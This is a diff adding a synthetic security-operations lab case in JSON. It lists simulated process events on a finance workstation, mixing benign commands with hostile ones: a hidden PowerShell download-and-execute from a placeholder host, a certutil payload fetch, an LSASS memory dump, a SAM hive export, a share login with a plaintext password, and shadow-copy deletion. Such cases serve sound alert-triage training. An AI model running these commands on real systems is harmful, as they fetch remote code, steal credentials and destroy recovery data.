@@ -1,0 +1,35 @@
+{
+ "case_id": "CASE-003",
+ "alert_id": "SOC-003",
+ "scenario": "Unusual process activity on a finance workstation",
+ "synthetic": true,
+ "note": "Synthetic lab case for P9 step 6. Command lines are hand-written for this case; none is in the P9 development or holdout sets (checked by test). Account names, hosts, IPs and the password are fake and exist to show masking.",
+ "device": "fin-ws-017",
+ "events": [
+  {"event_id": "PR-001", "time": "2026-12-01T08:02:11Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "msiexec /i C:\\Installers\\Contoso-Agent-5.2.msi /qn"},
+  {"event_id": "PR-002", "time": "2026-12-01T08:15:40Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "powershell.exe -NoProfile -File C:\\Scripts\\Signed\\Rotate-Logs.ps1"},
+  {"event_id": "PR-003", "time": "2026-12-01T09:41:03Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://update-check.example.net/s.ps1')\""},
+  {"event_id": "PR-004", "time": "2026-12-01T09:43:27Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "certutil.exe -urlcache -split -f http://203.0.113.50/a.txt C:\\Users\\jdoe\\AppData\\Local\\Temp\\a.exe"},
+  {"event_id": "PR-005", "time": "2026-12-01T09:47:55Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\l.dmp full"},
+  {"event_id": "PR-006", "time": "2026-12-01T09:52:18Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "reg.exe save HKLM\\SAM C:\\ProgramData\\sam.save"},
+  {"event_id": "PR-007", "time": "2026-12-01T10:05:09Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "net use \\\\fs-hr01\\c$ /user:CORP\\svc_backup Autumn2026!"},
+  {"event_id": "PR-008", "time": "2026-12-01T10:30:44Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "robocopy D:\\Finance \\\\nas02\\backup\\Finance /MIR /R:1 /W:1"},
+  {"event_id": "PR-009", "time": "2026-12-01T11:12:30Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "schtasks /query /tn \"\\Microsoft\\Windows\\WindowsUpdate\\Scheduled Start\""},
+  {"event_id": "PR-010", "time": "2026-12-01T11:58:02Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "vssadmin.exe delete shadows /all /quiet"}
+ ],
+ "known_gaps": [
+  "No parent process or process lineage in this case.",
+  "No network or file events; command lines only.",
+  "Synthetic data, not real telemetry."
+ ]
+}
